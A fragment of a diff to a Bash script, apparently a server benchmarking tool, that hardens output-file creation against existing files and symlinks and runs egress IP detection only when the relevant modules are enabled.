-        if ! touch "$OUTPUT_FILE" 2>/dev/null; then
-            echo -e "${Font_Red}${Font_B}${L[err_out_write]}${Font_Suffix}" >&2
-            exit 11
-        fi
-        # Remove empty placeholder if SVG mode splits into *_hw.svg / *_ip_v4.svg / *_net.svg
         if [[ "$OUTPUT_FILE" =~ \.[sS][vV][gG]$ ]]; then
+            local svg_cand
+            for svg_cand in "$OUTPUT_FILE" \
+                "$(svg_output_target_path hw)" \
+                "$(svg_output_target_path ip_v4)" \
+                "$(svg_output_target_path ip_v6)" \
+                "$(svg_output_target_path net)"; do
+                if [[ -e "$svg_cand" || -L "$svg_cand" ]]; then
+                    echo -e "${Font_Red}${Font_B}${L[err_out_exists]}${Font_Suffix}" >&2
+                    exit 10
+                fi
+            done
+            if ! ( set -o noclobber; : >"$OUTPUT_FILE" ) 2>/dev/null; then
+                echo -e "${Font_Red}${Font_B}${L[err_out_write]}${Font_Suffix}" >&2
+                exit 11
+            fi
             rm -f "$OUTPUT_FILE"
         else
+            if [[ -e "$OUTPUT_FILE" || -L "$OUTPUT_FILE" ]]; then
+                echo -e "${Font_Red}${Font_B}${L[err_out_exists]}${Font_Suffix}" >&2
+                exit 10
+            fi
+            if ! ( set -o noclobber; : >"$OUTPUT_FILE" ) 2>/dev/null; then
+                echo -e "${Font_Red}${Font_B}${L[err_out_write]}${Font_Suffix}" >&2
+                exit 11
+            fi
             _OUTPUT_CREATED=1
         fi
     fi
@@ -16388,7 +21683,9 @@ main() {
     init_ephemeral_workspace
     ensure_dependencies
 
-    detect_egress_ips
+    if [[ $RUN_MOD_IP -eq 1 || $RUN_MOD_NET -eq 1 || ( $RUN_MOD_HW -eq 1 && $SKIP_GB5 -eq 0 ) ]]; then
+        detect_egress_ips
+    fi
 
     if [[ $RUN_MOD_IP -eq 1 || $RUN_MOD_NET -eq 1 ]]; then
         if [[ -n "$USE_NIC" && $HAS_V4 -eq 0 && $HAS_V6 -eq 0 ]]; then
